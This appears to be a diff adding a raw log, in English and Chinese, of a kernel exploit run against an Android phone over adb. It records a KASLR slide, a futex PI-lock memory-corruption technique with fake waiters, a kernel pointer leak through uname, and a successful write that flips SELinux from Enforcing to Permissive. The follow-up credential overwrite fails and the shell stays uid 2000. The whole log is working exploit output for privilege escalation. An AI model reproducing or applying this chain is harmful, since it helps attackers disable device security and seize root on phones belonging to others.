@@ -1,0 +1,102 @@
+bash.exe: warning: could not find /tmp, please create!
+=== v15 start Tue Dec  1 05:22:36     2026 ===
+List of devices attached
+34493389160027Q	device
+
+751.05 5241.14
+1
+Enforcing
+load iter 1 = 1
+LOAD OK
+../ksu-build/hello54_dev.ko: 1 file pushed, 0 skipped. 9.7 MB/s (76800 bytes in 0.008s)
+post_hello_dev.sh: 1 file pushed, 0 skipped. 0.0 MB/s (418 bytes in 0.010s)
+-rw-rw-rw- 1 shell shell 76800 2026-12-01 05:20 /data/local/tmp/hello54_dev.ko
+-rwxr-xr-x 1 shell shell   418 2026-12-01 05:20 /data/local/tmp/post_hello_dev.sh
+build/perfips: 1 file pushed, 0 skipped. 47.3 MB/s (2145320 bytes in 0.043s)
+loops=135135232
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 34.5 MB/s (5014167 bytes in 0.138s)
+SLIDE_RESULT: SLIDE 15cf000000
+S=15cf000000
+build/prbin: 1 file pushed, 0 skipped. 8.7 MB/s (84432 bytes in 0.009s)
+Tue Dec  1 05:22:56 CST 2026
+[I] futex words C=0x74cc402000 PI=0x74cc403000 N=0x74cc404000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=15cf000000 target=ffffffd5e192d358 fake_lock=ffffffd5e192d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm3f41]  USEMAIN=1
+[EH] 读 /data/local/tmp/ghost_sen_state 失败 errno=2(No such file or directory)
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=0 (0=干净起步)
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[W] 我的 comm = [gh3f413f43] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=0
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[V] 靶子线程起来了: tid=16197 comm=[gk3f413f45] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffd5e192d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d8bb1a3ec0ffffff000000000000000058d392e1d5ffffffd8bb1a3ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d8bb1a3ec0ffffff000000000000000058d392e1d5ffffffd8bb1a3ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[scan] name+20 = ffffffc03e1abbd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc03e1abbd8 ⇒ 带=[ffffffc03e1abb90,ffffffc03e1abd90) 假lock#2=[ffffffc03e1abb90,ffffffc03e1abbd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffd5e1b18000 值=ffffffd5e1b30020 假lock=ffffffc03e1abc38 prio=119 fops=ffffffc03e1abcd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=5795 task=ffffffbab0b2b480 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = 0000000000000000 (hits 0 agree 0) USEMAIN=1
+[SLA] x USEMAIN but main-task missing/disagree -> no blind punch
+[SEN] × 认不出自己的 task_struct ⇒ 一发不盲打 ⇒ 收工
+[O] lock C ret=0 errno=0
+[H] 结束 tries=2 hit=1 wrote=1 TASK=0000000000000000 最终 sysname=4c696e7501000000000000000000000000000000d8bb1a3ec0ffffff000000000000000058d392e1d5ffffffd8bb1a3ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362[SEN] 已记录 senfail=22 到 /data/local/tmp/ghost_sen_state
+[SEN] 收尾清理: (无残留 helper 文件)
+[k] 收尾: 共 2 个孩子挂起; TASK=0000000000000000 enforce='0' ⇒ 放它们去 exec
+[k] 放 2 个孩子去 exec(被改过 cred 的那个应当报 uid=0)
+[KID>out] KID 16215
+KID 16214
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_s[KID>out] NO
+NO
+getenforce: getenforce: Permissive
+caps: Permissive
+caps: CapEff:	0000000000000000
+Seccomp:	0
+CapEff:	0000000000000000
+Seccomp:	0
+[k] 共捞回 872 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+PR RC=0
+830.28 5738.58
+=== hello.out ===
+cat: /data/local/tmp/hello.out: No such file or directory
+=== pr tail ===
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_s[KID>out] NO
+NO
+getenforce: getenforce: Permissive
+caps: Permissive
+caps: CapEff:	0000000000000000
+Seccomp:	0
+CapEff:	0000000000000000
+Seccomp:	0
+[k] 共捞回 872 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+done Tue Dec  1 05:23:56     2026
